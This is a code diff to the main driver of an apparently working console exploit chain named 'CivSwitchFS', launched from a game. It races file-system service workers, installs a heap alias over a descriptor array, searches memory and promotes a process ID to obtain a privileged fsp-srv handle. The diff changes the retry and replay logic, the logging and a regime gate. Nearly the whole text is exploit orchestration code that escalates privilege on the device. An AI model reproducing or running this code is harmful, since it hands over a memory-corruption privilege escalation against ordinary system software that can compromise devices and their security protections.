@@ -7,9 +7,9 @@
 
 import coreRuntime, {waitMs} from "./core/runtime.mjs";
 import {advanceShotPlan, classifyShotVerdict, createFspIdentityConfig, DEFAULT_TRIGGER_DELAY_NS,
-    nextShotStreak, planAimLadder,
-    deriveMarkerOffset, LOG_RELAY_HOST, LOG_RELAY_PORT, planSafeShots,
-    planShotComposition, resolveCacheFloors, resolveTriggerDelay, VERBOSE_LOGGING} from "./core/config.mjs";
+    nextShotStreak, planAimLadder, planNextAttemptConfig,
+    deriveMarkerOffset, LOG_RELAY_HOST, LOG_RELAY_PORT,
+    planShotComposition, VERBOSE_LOGGING} from "./core/config.mjs";
 import {
     borrowRawThreadScheduling,
     openFspSessions,
@@ -27,11 +27,9 @@ import {
     prepareDirectAliasState,
     installDirectPin,
     installCacheAlias,
-    openPrePinConditioning,
-    conditionCacheBeforePin,
-    createAliasStatusMessage
+    openPrePinConditioning
 } from "./core/steps/alias.mjs";
-import {groomContentCache} from "./core/steps/groom.mjs";
+import {cleanupRegimeDrain, runRegimeGate} from "./core/steps/regime.mjs";
 import {
     prepareReleaseNeighbors,
     captureReleaseBaseline,
@@ -47,18 +45,23 @@ import {
 import {createFspIdentityHelpers} from "./core/helpers/index.mjs";
 import {canSafelyRetryAttempt, isSafeToRestartAfterFailure} from "./core/helpers/safety-verdict.mjs";
 import {runPromotionStep} from "./core/steps/promotion.mjs";
+import {releaseClassPageBursts} from "./core/helpers/class-page.mjs";
 import {
     formatAddressResults,
+    formatAliasInstallResult,
     formatAliasPrefixProbe,
+    formatAliasReadbackVerdict,
     formatAliasResult,
     formatAliasTiming,
+    formatClassPageBurstSummary,
     formatCleanupResult,
     formatCode,
-    formatDrainSummary,
     formatFailureSuffix,
-    formatGroomMessage,
+    formatPromotionPidSummary,
     formatPromotionResult,
+    formatPromotionUserTestSummary,
     formatRetirementResult,
+    formatRunFailureSummary,
     formatStorageReadProtocol,
     formatAttemptStateLine,
     formatRegimeLine,
@@ -70,6 +73,7 @@ import {
     setVerboseLogging,
     isVerboseLogging,
     log,
+    logMilestone,
     verboseLog
 } from "./core/logger.mjs";
 import {
@@ -90,19 +94,24 @@ const {
     readAllocationCounters,
 } = coreRuntime;
 
-const BASE_ATTEMPTS = 5;
 /*
- * Diagnostic runs stop before PID promotion, so they never prove the exploit. Six attempts
- * provide a small sample for checking repeatability of the selected stopping stage; a
- * calibration run overrides the count through BENCH_ATTEMPT_LIMIT.
+ * Attempts a production run may spend: one per burst entry. The sweep is six sizes (0 to 5 pages
+ * held, runs of two to seven pages). A run that reads six full shorts has proven Z >= 8, where
+ * the calibrated aim cannot reach.
  */
-const BENCH_MODE_ATTEMPT_LIMIT = 6;
+const BASE_ATTEMPTS = 6;
 const RETRY_PAUSE_MS = 100;
 
 // ----- Entry point -----
 
 export async function run() {
-    installLoaderLogPatch();
+    /*
+     * Built first: it decides whether the log panel is installed, and the patch has to be in
+     * place before the first line the run writes.
+     */
+    const defaultTimingConfig = createFspIdentityConfig();
+
+    installLoaderLogPatch({overlay: defaultTimingConfig.LOG_VISUAL_OVERLAY !== false});
 
     let logRelay = null;
     let previousLog = null;
@@ -127,29 +136,33 @@ export async function run() {
                 return previousLog.apply(this, args);
             };
             relayLog.clear = previousLog.clear;
+            relayLog.requestFrame = previousLog.requestFrame;
             globalThis.log = relayLog;
         }
     }
 
-    const defaultTimingConfig = createFspIdentityConfig();
-    const benchMode = defaultTimingConfig.BENCH_STOP_AFTER !== "off";
-
-    if (benchMode) {
-        await clearVisualLog();
-    }
-
-    const previousVerboseLogging = setVerboseLogging(VERBOSE_LOGGING || benchMode || logRelay !== null ||
+    const previousVerboseLogging = setVerboseLogging(VERBOSE_LOGGING || logRelay !== null ||
     globalThis.__CIVSWITCHFS_FORCE_VERBOSE__ === true);
     const runControl = {
         stopRequested: false,
         stopLogPromise: Promise.resolve(),
         verbosityLogPromise: Promise.resolve(),
         currentAttempt: 0,
+        /*
+         * The index every per-attempt schedule reads. It equals `currentAttempt` until a hit is
+         * replayed, which holds it while the attempt number grows, so the retry fires the same
+         * burst, floors, marker and warm-up as the attempt that proved the geometry.
+         */
+        configAttempt: 1,
+        replayIndex: 0,
+        replayTotal: 0,
         runStartedAt: null,
         /* The pin cost a wave measured, kept across attempts because it is a build property. */
         pinCostReference: null,
         /* The safe shot plan, resolved once per run; null keeps the calibrated aim. */
-        shotPlan: null
+        shotPlan: null,
+        /* The attempt that ended the loop, read once after it returns for the run summary. */
+        lastAttemptResult: null
     };
     let inputControls = null;
     const runTotals = {
@@ -158,6 +171,10 @@ export async function run() {
         aliasOriginal: 0,
         aliasDisplaced: 0,
         aliasReadbackFailed: 0,
+        aliasHitBursts: [],
+        addressAttempts: 0,
+        addressQualified: 0,
+        pidPromotionVerified: 0,
         wavesAttempts: 0,
         wavesPin: 0,
         wavesCopy: 0
@@ -191,36 +208,64 @@ export async function run() {
 
         await log("==========================\n" +
             "CivSwitchFS (reworked) by Nerisma\n" +
-            "Thanks to Slapah, Pepsipu, Kurumuz and Alula\n" +
+            "Thanks to Slapah, Pepsipu, Kurumuz, Alula and Solanum\n" +
             "==========================");
-        await log("Waiting 1 second for the game to stabilize...");
-        await waitMs(1000);
-
-        let loggingModeMessage;
-
-        if (isVerboseLogging()) {
-            loggingModeMessage = "Verbose logging is on (controller Y toggles the mode).";
-        } else {
-            loggingModeMessage = "Normal logging is on (controller Y enables verbose summaries).";
-        }
-
-        await log(loggingModeMessage);
 
         /*
          * Measure the tick rate before any wave, because every span the gates compare is
          * converted with it. Two lines of log and 30 ms of sleep buy a build-independent
-         * definition of "300 microseconds".
+         * definition of "300 microseconds". The calibration itself runs on every run; only its
+         * line moves to verbose.
          */
-        await log(formatTickCalibration(calibrateSystemTickFrequency()));
+        const tickCalibration = calibrateSystemTickFrequency();
+        const tickCalibrationMessage = formatTickCalibration(tickCalibration);
 
-        for (const contextLine of formatRunContext(defaultTimingConfig)) {
-            await log(contextLine);
+        /*
+         * Everything below describes the run, not what the run found: the logging mode, the tick
+         * rate the gates converted with, the run's name and its settings. A production run keeps
+         * them off the screen so the first attempt starts four lines higher; a bench, a relayed run
+         * and a verbose run keep writing them, and those are the logs read weeks later
+         * (`RUN_INTENT`, `tools/analyse-runs.mjs`).
+         */
+        if (isVerboseLogging()) {
+            await verboseLog("Verbose logging is on (controller Y toggles the mode).");
+            await verboseLog(tickCalibrationMessage);
+
+            for (const contextLine of formatRunContext(defaultTimingConfig)) {
+                await verboseLog(contextLine);
+            }
+        } else if (!tickCalibration.ok) {
+            /*
+             * A run that measured no usable rate keeps the built-in one, and every timing gate then
+             * compares spans converted with a rate this build may not have. That anomaly belongs on
+             * screen even when the rest of the run is quiet.
+             */
+            await log(tickCalibrationMessage);
         }
 
+        const regimeGate = await runRegimeGate({config: defaultTimingConfig});
+
+        if (!regimeGate.ok) {
+            await log("REGIME GATE: setup failure (" + String(regimeGate.error) +
+                "), the run stops before any attempt.");
+            return;
+        }
+
+        await log("Starting attempts.");
+
         await runAttemptLoop({defaultTimingConfig, runControl, runTotals});
+
+        /* The gate's drain files go back only here, after the attempts: deleting them inside the
+         * gate would feed the next cycle's create through the deferred returns, which is the
+         * recycling the monotonic cycle exists to avoid. */
+        await cleanupRegimeDrain({config: defaultTimingConfig});
+        await logRunFailureSummary({runControl, runTotals});
     } catch (error) {
         await log("Unexpected error. Checking cleanup status.");
-        await verboseLog("Workflow error: " + String(error?.message || error));
+
+        if (isVerboseLogging()) {
+            await verboseLog("Workflow error: " + String(error?.message || error));
+        }
     } finally {
         await waitMs(0);
         try {
@@ -239,23 +284,6 @@ export async function run() {
             }
 
             closeLogRelay(logRelay);
-            try {
-                if (benchMode) {
-                    let finalSummary;
-
-                    finalSummary = formatDirectAliasSummary(runTotals);
-
-                    if (finalSummary) {
-                        await log(finalSummary);
-                        await log("Log display done");
-                    }
-                }
-            } catch (error) {
-                try {
-                    await log("Could not display the final summary: " +
-                        String(error?.message || error));
-                } catch {}
-            }
         }
     }
 }
@@ -264,15 +292,19 @@ export async function run() {
 
 /** Run attempts until one succeeds, the state turns unsafe, the user stops the run, or the retry limit is reached. */
 async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
-    const benchMode = defaultTimingConfig.BENCH_STOP_AFTER !== "off";
-    const benchLimit = Number.isInteger(defaultTimingConfig.BENCH_ATTEMPT_LIMIT) &&
-        defaultTimingConfig.BENCH_ATTEMPT_LIMIT > 0
-        ? defaultTimingConfig.BENCH_ATTEMPT_LIMIT : BENCH_MODE_ATTEMPT_LIMIT;
-    const attemptLimit = benchMode ? benchLimit : BASE_ATTEMPTS;
+    let attemptLimit = BASE_ATTEMPTS;
+    const hitReplayAttempts = Number.isInteger(defaultTimingConfig.HIT_REPLAY_ATTEMPTS) &&
+        defaultTimingConfig.HIT_REPLAY_ATTEMPTS > 0 ? defaultTimingConfig.HIT_REPLAY_ATTEMPTS : 0;
 
-    let consecutiveReadbackFailures = 0;
-
-    await log("Using the built-in race timing schedule.");
+    /*
+     * The index every per-attempt schedule reads, and the replays still owed at it. Only a full
+     * short advances it: a hit holds (the run is exactly the dose, so the next page charged is
+     * the over-carve) and so does an attempt that read no usable verdict
+     * (`planNextAttemptConfig`).
+     */
+    let configAttempt = 1;
+    let replaysLeft = 0;
+    let replayArmed = false;
 
     for (let attempt = 1; attempt <= attemptLimit; attempt++) {
         if (runControl.stopRequested) {
@@ -283,25 +315,31 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
             runControl.runStartedAt = Date.now();
         }
 
-        await log("======== ATTEMPT " + attempt + " ========");
+        await logMilestone("======== ATTEMPT " + attempt + " ========");
 
-        if (defaultTimingConfig.CACHE_FLOOR_SCHEDULE.length) {
-            const attemptFloors = resolveCacheFloors(defaultTimingConfig.CACHE_FLOOR_SCHEDULE,
-                                                     attempt,
-                                                     defaultTimingConfig.WINDOW_MINIMUM_CACHE_HELD,
-                                                     defaultTimingConfig.FIELD_MINIMUM_CACHE_HELD,
-                                                     defaultTimingConfig.CACHE_FLOOR_CLAMP_LAST === true);
+        runControl.currentAttempt = attempt;
+        runControl.configAttempt = configAttempt;
+        runControl.replayIndex = 0;
+        runControl.replayTotal = 0;
 
-            await log("Cache floors: window=0x" + attemptFloors.window.toString(16) +
-                " · field=0x" + attemptFloors.field.toString(16));
+        if (replaysLeft > 0) {
+            runControl.replayIndex = hitReplayAttempts - replaysLeft + 1;
+            runControl.replayTotal = hitReplayAttempts;
+        }
+
+        if (isVerboseLogging()) {
+            await verboseLog("Cache floors: window=0x" +
+                defaultTimingConfig.WINDOW_MINIMUM_CACHE_HELD.toString(16) +
+                " · field=0x" + defaultTimingConfig.FIELD_MINIMUM_CACHE_HELD.toString(16));
         }
 
         if (runControl.stopRequested) {
             return;
         }
 
-        runControl.currentAttempt = attempt;
         const result = await runTrackedAttempt(runControl);
+
+        runControl.lastAttemptResult = result;
         accumulateRunTotals(runTotals, result);
 
         if (runControl.stopRequested || result.stoppedByUser) {
@@ -323,6 +361,70 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
         }
 
         /*
+         * The verdict is what the sweep is allowed to rest on, so it is read once and names its
+         * own limits: only a short whose copy ran every step authorises one more held page.
+         */
+        const verdict = classifyShotVerdict({state: result.aliasReadbackState,
+            miss: result.aliasReadbackMiss});
+        const copyComplete = Number(result.aliasStepsExpected) > 0 &&
+            Number(result.aliasStepsCompleted) === Number(result.aliasStepsExpected);
+        /*
+         * The dose is the other half of the proof. Under-delivery lands the buffer farther from
+         * the array, so a short read with a partial dose says the dose was small, not that the run
+         * is big. One wave that carried the full dose is enough to make the readback speak.
+         */
+        const doseProof = Number(result.doseFullWaves) > 0;
+        /*
+         * A hit whose address stage ran and failed is replayed instead of advancing the sweep:
+         * the readback proved the geometry, and the address miss does not refute it. A blind
+         * search says the same thing one stage earlier (ALIAS-48): the hit is proven, the miss
+         * is downstream of it. The quota is armed once per run, so a boot where the address
+         * stage never qualifies still ends on its attempt limit instead of replaying forever.
+         */
+        const hitNeedsReplay = verdict === "hit" &&
+            (result.searchBlind === true ||
+                (result.addressAttempted === true && result.addressQualified !== true));
+        const replayPlan = planNextAttemptConfig({configAttempt, replaysLeft, hitNeedsReplay,
+            replayLimit: replayArmed ? 0 : hitReplayAttempts, verdict, copyComplete, doseProof});
+
+        if (replayPlan.armed) {
+            const reason = result.addressFailureReason
+                ? " (" + String(result.addressFailureReason).replace(/-/g, " ") + ")" : "";
+
+            attemptLimit += hitReplayAttempts;
+            replayArmed = true;
+            await log("Safe shot hit, but the address stage was not qualified" + reason +
+                ": the shot proved the geometry, so the next " + hitReplayAttempts +
+                " attempts replay the same configuration instead of moving to the next one.");
+        } else if (replayPlan.configAttempt === configAttempt) {
+            /*
+             * Name every hold. A sweep that stops climbing looks like a struck attempt in the
+             * log, and the reason is the whole safety argument of the burst arm.
+             */
+            if (verdict === "hit") {
+                await log("Safe shot hit: the sweep holds configuration " + configAttempt +
+                    " because the hit landed when the run was exactly the dose, and one more held page would be the over-carve.");
+            } else if (verdict !== "short") {
+                await log("Attempt read no usable verdict (" + verdict + " · copy-steps=" +
+                    Number(result.aliasStepsCompleted || 0) + "/" +
+                    Number(result.aliasStepsExpected || 0) + "), so the sweep holds configuration " +
+                    configAttempt + " instead of charging another page on it.");
+            } else if (doseProof !== true) {
+                await log("Safe shot read short, but no copy wave carried the full dose (0 of " +
+                    Number(result.doseWaves || 0) + " waves), so the sweep holds configuration " +
+                    configAttempt + " instead of charging a page on a short that only proves the dose was small.");
+            } else {
+                await log("Safe shot read short, but the copy stopped at " +
+                    Number(result.aliasStepsCompleted || 0) + "/" +
+                    Number(result.aliasStepsExpected || 0) + " steps, so the sweep holds configuration " +
+                    configAttempt + " instead of charging another page on an incomplete proof.");
+            }
+        }
+
+        configAttempt = replayPlan.configAttempt;
+        replaysLeft = replayPlan.replaysLeft;
+
+        /*
          * The safe shot plan decides here, before the readback-failure accounting: a rung is
          * safe on its own, so the plan only moves on after a verdict that proved the array
          * intact, and it stops on anything else. A damaged array must never be followed by a
@@ -336,7 +438,10 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
             return;
         }
 
-        if (shotDecision?.action === "advance" || shotDecision?.action === "hold") {
+        if (shotDecision?.action === "advance" && attempt === attemptLimit) {
+            await log("Safe shot read back short on the run's last attempt: the array is intact, " +
+                "but the attempt budget ends here, so no longer aim is fired.");
+        } else if (shotDecision?.action === "advance" || shotDecision?.action === "hold") {
             await log(shotDecision.message);
         }
 
@@ -351,39 +456,6 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
             await log("The readback found the marker inside the descriptor array: this aim was longer than the distance, so the copy already rewrote the array. Stopping instead of shooting the same shot again.");
             await log("State is safe to restart, but the heap is no longer the calibrated one: reboot the console hard (hold power 15 seconds) before the next run.");
             await logSafeRestartStatus(result);
-            return;
-        }
-
-        if (result.aliasReadbackState === "original" ||
-            result.aliasReadbackState === "displaced") {
-            consecutiveReadbackFailures++;
-        } else if (result.aliasReadbackState === "aliased") {
-            consecutiveReadbackFailures = 0;
-        }
-
-        /*
-         * A non-positive limit disarms the stop. A calibration sweep is made of expected
-         * misses, so stopping on them would end the run before its last aims. The control
-         * attempt is the stop that replaces it: one reference that has to alias.
-         */
-        const abortAfter = defaultTimingConfig.READBACK_FAILURE_ABORT_ATTEMPTS;
-        const abortArmed = Number.isInteger(abortAfter) && abortAfter > 0;
-        const controlAttempt = defaultTimingConfig.CONTROL_ATTEMPT;
-        const controlArmed = Number.isInteger(controlAttempt) && controlAttempt > 0;
-
-        if (controlArmed && attempt === controlAttempt && result.aliasReadbackState !== "aliased") {
-            await log("The control attempt did not alias: " + attempt + " ran marker 0x" +
-                Number(result.markerOffset ?? 0).toString(16) + " at the neutral dose and read back " +
-                (result.aliasReadbackState || "no readback") + ".");
-            await log("The session's heap is not the one the calibration was made in, so no later " +
-                "aim can be read against it. Reboot the console hard (hold power 15 seconds) and rerun.");
-            return;
-        }
-
-        if (abortArmed && consecutiveReadbackFailures >= abortAfter) {
-            await log("The alias readback found no usable alias on " + consecutiveReadbackFailures +
-                " consecutive attempts; stopping instead of writing more waves.");
-            await log("State is safe to restart, but the heap is not fresh: reboot the console hard (hold power 15 seconds) before the next run.");
             return;
         }
 
@@ -404,6 +476,10 @@ function accumulateRunTotals(runTotals, result) {
 
     if (result.aliasReadbackState === "aliased") {
         runTotals.aliasConfirmed++;
+
+        if (Number.isSafeInteger(result.burstPages) && result.burstPages >= 0) {
+            runTotals.aliasHitBursts.push(result.burstPages);
+        }
     } else if (result.aliasReadbackState === "original") {
         runTotals.aliasOriginal++;
     } else if (result.aliasReadbackState === "displaced") {
@@ -412,9 +488,20 @@ function accumulateRunTotals(runTotals, result) {
         runTotals.aliasReadbackFailed++;
     }
 
+    if (result.addressAttempted === true) {
+        runTotals.addressAttempts++;
+    }
+
+    if (result.addressAttempted === true && result.addressQualified === true) {
+        runTotals.addressQualified++;
+    }
+
+    if (result.pidPromotionVerified === true) {
+        runTotals.pidPromotionVerified++;
+    }
+
     if (result.pinWaves || result.copyWaves) {
         runTotals.wavesAttempts++;
-        /* `pinWaves` is the whole setup phase: pin creation plus the warm-up waves. */
         runTotals.wavesPin += result.pinWaves || 0;
         runTotals.wavesCopy += result.copyWaves || 0;
     }
@@ -422,10 +509,38 @@ function accumulateRunTotals(runTotals, result) {
 
 // ----- Attempt execution -----
 
+/**
+ * Print the one-line run summary after the loop, when the last attempt is the failure that
+ * ended it. A success already printed its proof, a stop belongs to the operator, a bench
+ * prints its own summary, and verbose mode already carries the per-attempt detail.
+ */
+async function logRunFailureSummary({runControl, runTotals}) {
+    const lastAttempt = runControl.lastAttemptResult;
+    const summarize = Boolean(lastAttempt &&
+        lastAttempt.permissionProven !== true &&
+        lastAttempt.stoppedByUser !== true &&
+        runControl.stopRequested !== true &&
+        !isVerboseLogging());
+
+    if (!summarize) {
+        return;
+    }
+
+    const summary = formatRunFailureSummary(runTotals, lastAttempt, runControl.currentAttempt);
+
+    if (summary) {
+        await log(summary);
+    }
+}
+
 async function runTrackedAttempt(runControl = null) {
     coreRuntime.resetStorageReadProtocol();
 
     const attemptState = createAttemptState();
+
+    /* The loop decides the replay; the attempt line has to say which sample this was. */
+    attemptState.replayIndex = runControl?.replayIndex || 0;
+    attemptState.replayTotal = runControl?.replayTotal || 0;
 
     const tracker = beginAllocationTracking();
 
@@ -448,16 +563,24 @@ async function runTrackedAttempt(runControl = null) {
 
         executionError = errorName + String(error?.message || error);
         await log("Attempt failed: " + executionError + "; checking cleanup.");
-        await verboseLog("Attempt error: " + executionError);
+
+        if (isVerboseLogging()) {
+            await verboseLog("Attempt error: " + executionError);
+        }
     } finally {
         try {
             await beginCleanupLog(attemptState);
+            await thawThreadFreeze(attemptState, "attempt cleanup");
+            await releaseHeldClassPages(attemptState, "attempt cleanup");
             await runHoleCleanupHandler(attemptState);
         } catch (error) {
             executionError = executionError ||
                 "independent /hole cleanup threw: " +
                 String(error?.message || error);
-            await verboseLog("Cleanup error: " + executionError);
+
+            if (isVerboseLogging()) {
+                await verboseLog("Cleanup error: " + executionError);
+            }
         } finally {
             trackingEnded = endAllocationTracking(tracker);
         }
@@ -469,12 +592,20 @@ async function runTrackedAttempt(runControl = null) {
     const attemptStatusMessage = createAttemptStatusMessage(attemptState, executionError, trackingEnded);
 
     if (attemptStatusMessage) {
-        await log(attemptStatusMessage);
+        await logMilestone(attemptStatusMessage);
     }
 
     await log(formatAttemptStateLine(attemptState, runControl?.currentAttempt));
     await log(formatRegimeLine(attemptState));
-    await log(formatStorageReadProtocol(coreRuntime.STORAGE_READ_PROTOCOL));
+
+    const storageProtocol = coreRuntime.STORAGE_READ_PROTOCOL;
+
+    if (isVerboseLogging()) {
+        await verboseLog(formatStorageReadProtocol(storageProtocol));
+    } else if (Number(storageProtocol?.missing) > 0) {
+        await log("IPC PROTOCOL: " + Number(storageProtocol.missing) +
+            " storage read replies were missing the SFCO header.");
+    }
 
     // A retained promotion keeps its endpoint active on purpose.
     if (!attemptState.promotionRetained &&
@@ -484,7 +615,9 @@ async function runTrackedAttempt(runControl = null) {
     }
 
     if (executionError) {
-        await verboseLog("Attempt ended after an error; retry checks are incomplete.");
+        if (isVerboseLogging()) {
+            await verboseLog("Attempt ended after an error; retry checks are incomplete.");
+        }
     }
 
     const completedWithCleanSession = Boolean(!executionError &&
@@ -497,7 +630,8 @@ async function runTrackedAttempt(runControl = null) {
     if (completedWithCleanSession) {
         await clearVisualLog();
         const elapsedSeconds = ((Date.now() - runControl?.runStartedAt) / 1000).toFixed(1);
-        await log("You just Civ Sevened your machine in " + elapsedSeconds + " s, congrats!");
+        await log("You just Civ Sevened your machine in " + elapsedSeconds + " s" +
+            formatBurstNote(attemptState) + ", congrats!");
         await log("Cleanup verified: the god fsp-srv handle and its storage remain.");
     }
 
@@ -514,35 +648,32 @@ async function runTrackedAttempt(runControl = null) {
  * and records how much cleanup the attempt already owes when a phase gives up.
  */
 async function runPayload(attemptState, runControl = null) {
+    /*
+     * Every per-attempt schedule reads the configuration index, not the attempt number: a replay
+     * holds the index, so the retry rebuilds the same burst, floors, marker and warm-up as the
+     * attempt that proved the geometry.
+     */
+    const scheduleAttempt = runControl?.configAttempt || 1;
     const shotPlan = resolveShotPlan(runControl);
     const shot = currentShot(shotPlan);
-    const config = createFspIdentityConfig({shot, attempt: runControl?.currentAttempt || 1});
-    const cacheFloors = resolveCacheFloors(config.CACHE_FLOOR_SCHEDULE,
-                                           runControl?.currentAttempt,
-                                           config.WINDOW_MINIMUM_CACHE_HELD,
-                                           config.FIELD_MINIMUM_CACHE_HELD,
-                                           config.CACHE_FLOOR_CLAMP_LAST === true);
-
-    /*
-     * Both floors, not just the field one: `checkWindow` tests its own floor before the
-     * copy acceptance runs, so a low field floor alone would never see the 0x690 waves.
-     */
-    config.WINDOW_MINIMUM_CACHE_HELD = cacheFloors.window;
-    config.FIELD_MINIMUM_CACHE_HELD = cacheFloors.field;
+    const config = createFspIdentityConfig({shot, attempt: scheduleAttempt});
 
     if (!Number.isSafeInteger(attemptState.markerOffset)) {
-        attemptState.markerOffset = resolveMarkerOffset(config, runControl?.currentAttempt);
+        attemptState.markerOffset = resolveMarkerOffset(config, scheduleAttempt);
     }
 
     attemptState.shotRung = shot ? {index: shotPlan.index, total: shotPlan.shots.length,
         runPages: shot.runPages, guardCount: shot.guardCount, guardRoles: shot.guardRoles,
         payloadBytes: shot.payloadBytes, aim: shot.aim} : null;
+    /*
+     * The burst count this attempt is about to hold, so the line that carries the verdict also
+     * carries the run size it was tried on. `null` keeps the token off a disarmed run.
+     */
+    attemptState.burstPages = config.BURST_PAGE_SCHEDULE.length ? config.CLASS_PAGE_BURST_PAGES : null;
 
     if (shot) {
-        await log(formatShotRung(shot, shotPlan));
+        await logMilestone(formatShotRung(shot, shotPlan));
     }
-
-    config.DRAIN_MAX_OPENS = resolveDrainOpens(config, runControl?.currentAttempt);
 
     /*
      * A pin cost an earlier attempt measured is a build property, so it carries over: the
@@ -555,15 +686,13 @@ async function runPayload(attemptState, runControl = null) {
         config.PINNING_COST_LOCKED = true;
     }
 
-    /*
-     * The trigger delay is resolved once per attempt because that is when the plans are built:
-     * `buildPlans` bakes the value into the worker's steps, so it cannot change mid-attempt.
-     */
-    config.TRIGGER_DELAY_NS = resolveTriggerDelay(config.TRIGGER_DELAY_SCHEDULE,
-                                                  runControl?.currentAttempt,
-                                                  DEFAULT_TRIGGER_DELAY_NS);
+    /* `buildPlans` bakes the trigger delay into the worker's steps. */
+    config.TRIGGER_DELAY_NS = DEFAULT_TRIGGER_DELAY_NS;
     attemptState.triggerDelayUs = Math.round(config.TRIGGER_DELAY_NS / 1000);
-    await log("Trigger delay: " + attemptState.triggerDelayUs + "µs after the guard signal.");
+
+    if (isVerboseLogging()) {
+        await verboseLog("Trigger delay: " + attemptState.triggerDelayUs + "µs after the guard signal.");
+    }
 
     const helpers = createFspIdentityHelpers({
         optimizeRootCandidateScan: true,
@@ -601,6 +730,10 @@ async function runPayload(attemptState, runControl = null) {
  * pipeline running, or false after cleaning up whatever it had already done.
  */
 async function runGuardedPhases(ctx) {
+    if (ctx.config.FREEZE_GAME_THREADS === true && ctx.config.FREEZE_AT === "start") {
+        await applyThreadFreeze(ctx);
+    }
+
     if (!await openStorageAndWorkers(ctx)) {
         return;
     }
@@ -618,10 +751,6 @@ async function runGuardedPhases(ctx) {
 
     ctx.handles.prePinGroups = prePinResult.groups || [];
 
-    if (!await applyPrePinCacheConditioning(ctx)) {
-        return;
-    }
-
     if (!await prepareDirectPinPhase(ctx)) {
         return;
     }
@@ -631,17 +760,6 @@ async function runGuardedPhases(ctx) {
     }
 
     if (!await installAliasPhase(ctx, ctx.directAliasState)) {
-        return;
-    }
-
-    if (shouldStopAfterAlias(ctx.config)) {
-        await log(formatBenchWaveSummary(ctx));
-        await stopWithCleanup(ctx, {
-            reason: "Bench stop after the cache alias; skipping the memory search, address qualification and promotion.",
-            candidateCacheNeedsRetirement:
-                Boolean(ctx.alias?.candidateCacheNeedsRetirement),
-            workerStateSafe: ctx.addressCopy?.workerStateSafe === true
-        });
         return;
     }
 
@@ -662,25 +780,6 @@ async function runGuardedPhases(ctx) {
 
 // ----- Pipeline phases -----
 
-/** Stop a diagnostic bench after the direct alias readback, before memory discovery. */
-function shouldStopAfterAlias(config) {
-    return config.BENCH_STOP_AFTER === "alias";
-}
-
-/** Report what each stage cost in waves, so one bench run answers the distribution question. */
-function formatBenchWaveSummary(ctx) {
-    const totalWaves = ctx.alias?.wavesJoined || 0;
-    const readback = ctx.attemptState?.aliasReadbackState || "not-reached";
-    const landingSlot = ctx.attemptState?.aliasLandingSlot;
-
-    return "BENCH WAVES: alias=" + totalWaves +
-        " copy=" + (ctx.alias?.copyWavesTotal || 0) +
-        " total=" + totalWaves +
-        "; copy-steps=" + (ctx.alias?.copyStepsCompleted || 0) +
-        "; alias-readback=" + readback +
-        (Number.isInteger(landingSlot) ? " slot=" + landingSlot : "") + ".";
-}
-
 /**
  * S1 to S3 plus the heap baseline: everything an attempt needs before any worker
  * exists. Most failures here return `{ok: false}` and let the caller finish the
@@ -696,7 +795,11 @@ async function prepareFileSystemResources(ctx) {
 
     if (!schedulingResult?.ok) {
         await log("Could not prepare worker scheduling.");
-        await verboseLog(formatFailureSuffix(schedulingResult));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatFailureSuffix(schedulingResult));
+        }
+
         return {ok: false};
     }
 
@@ -706,7 +809,11 @@ async function prepareFileSystemResources(ctx) {
 
     if (!sessionSetup?.ok) {
         await log("Could not open the required file systems.");
-        await verboseLog(formatFailureSuffix(sessionSetup));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatFailureSuffix(sessionSetup));
+        }
+
         return {ok: false};
     }
 
@@ -737,7 +844,11 @@ async function prepareFileSystemResources(ctx) {
 
     if (!scratch?.ok) {
         await log("Could not prepare temporary save data.");
-        await verboseLog(formatFailureSuffix(scratch));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatFailureSuffix(scratch));
+        }
+
         return {ok: false};
     }
 
@@ -771,7 +882,11 @@ async function openStorageAndWorkers(ctx) {
     if (!storageSetup?.ok) {
         ctx.cleanupAttempted = true;
         await log("Could not prepare storage access.");
-        await verboseLog(formatFailureSuffix(storageSetup));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatFailureSuffix(storageSetup));
+        }
+
         return false;
     }
 
@@ -787,13 +902,17 @@ async function openStorageAndWorkers(ctx) {
     if (!triggerSetup?.ok) {
         ctx.cleanupAttempted = true;
         await log("Could not prepare file handles.");
-        await verboseLog(formatFailureSuffix(triggerSetup));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatFailureSuffix(triggerSetup));
+        }
+
         return false;
     }
 
     Object.assign(handles, triggerSetup);
 
-    await log("File-system access and save data are ready.");
+    await logMilestone("File-system access and save data are ready.");
     await log("Preparing workers...");
 
     const buffers = allocatePacketBuffers({
@@ -850,7 +969,11 @@ async function openStorageAndWorkers(ctx) {
     if (!pathPair?.ok) {
         ctx.cleanupAttempted = true;
         await log("Could not prepare auxiliary storage.");
-        await verboseLog(formatFailureSuffix(pathPair));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatFailureSuffix(pathPair));
+        }
+
         return false;
     }
 
@@ -883,7 +1006,7 @@ async function openStorageAndWorkers(ctx) {
     }
 
     ctx.waves = waveInfrastructure;
-    await log("Workers are ready.");
+    await logMilestone("Workers are ready.");
     return true;
 }
 
@@ -896,25 +1019,12 @@ async function prepareCandidatePhase(ctx) {
     const candidateReady = true;
     const workerStateSafe = ctx.workerStateSafe === true;
 
-    if (candidateReady && workerStateSafe && config.GROOM_FILL_BLOCKS > 0) {
-        const groom = await groomContentCache({
-            config, pktBuf: ctx.pktBuf, rootSession: handles.rootSession
-        });
-        const groomMessage = formatGroomMessage(groom);
-
-        if (groomMessage) {
-            await verboseLog(groomMessage);
-        }
-    }
-
     const candidate = await prepareCandidateStorage({
         config, helpers: ctx.helpers,
         candidateReady,
         pktBuf: ctx.pktBuf,
         rootSession: handles.rootSession,
         storageHandle: handles.storageHandle,
-        handleResources: handles,
-        onDrainSummary: result => log(formatDrainSummary(result)),
         workerStateSafe
     });
 
@@ -927,19 +1037,26 @@ async function prepareCandidatePhase(ctx) {
     ctx.attemptState.candidateOpenCounters = candidate?.openCounters || null;
     ctx.attemptState.baselinesOpenCounters = candidate?.baselinesCounters || null;
 
-    await log(createCandidateStorageMessage(candidate));
-    await verboseLog("Candidate storage: " +
-        (candidate?.failureReason || "verified") + " · allocation=" +
-        formatHeapDelta(candidate?.allocationCost ?? null));
